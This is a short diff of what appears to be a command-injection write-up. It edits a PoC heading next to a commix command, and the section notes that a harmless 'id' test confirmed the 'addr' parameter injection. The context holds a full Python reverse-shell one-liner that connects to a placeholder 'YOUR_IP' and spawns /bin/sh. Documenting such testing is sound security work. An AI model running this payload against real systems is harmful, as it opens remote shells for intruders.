@@ -195,7 +195,7 @@ python commix.py \
   --os-cmd="python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("YOUR_IP",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'"
 ```
 
-**PoC (verified against `http://localhost:8081`):** The GET `addr` parameter is the injection point.
+**PoC:** The GET `addr` parameter is the injection point.
 Swapping in a harmless `--os-cmd="id"` (in place of the reverse-shell payload, since capturing an
 actual callback needs a listener reachable from the target container, which this check does not
 have) confirms the injection point itself is real:
